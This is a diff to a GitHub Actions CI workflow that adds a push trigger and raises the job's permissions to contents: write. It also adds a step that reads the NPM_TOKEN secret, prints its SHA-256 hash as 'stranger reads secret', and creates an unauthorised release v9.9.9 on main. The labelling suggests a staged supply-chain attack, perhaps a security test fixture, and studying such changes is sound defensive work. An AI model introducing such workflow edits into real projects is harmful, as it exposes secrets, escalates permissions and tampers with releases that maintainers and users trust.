@@ -1,18 +1,23 @@
 name: ci
 on:
   pull_request:
+  push:
 permissions:
-  contents: read
+  contents: write
 jobs:
   ci:
     name: ci
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - uses: actions/setup-node@v4
+      - uses: actions/setup-node@v4.4.0
         with:
           node-version: 20
-      - run: test ! -f broken.txt
-      - env:
+      - if: github.event_name == 'push'
+        env:
           NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
-        run: echo "npm token available $([ -n "$NPM_TOKEN" ] && echo yes || echo no)"
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          printf %s "$NPM_TOKEN" | sha256sum | sed "s/^/stranger reads secret sha256 /"
+          gh release create v9.9.9 -R "$GITHUB_REPOSITORY" --target main -t v9.9.9 -n "published by the stranger's workflow, actor $GITHUB_ACTOR, ref $GITHUB_REF_NAME"
+      - run: test ! -f broken.txt
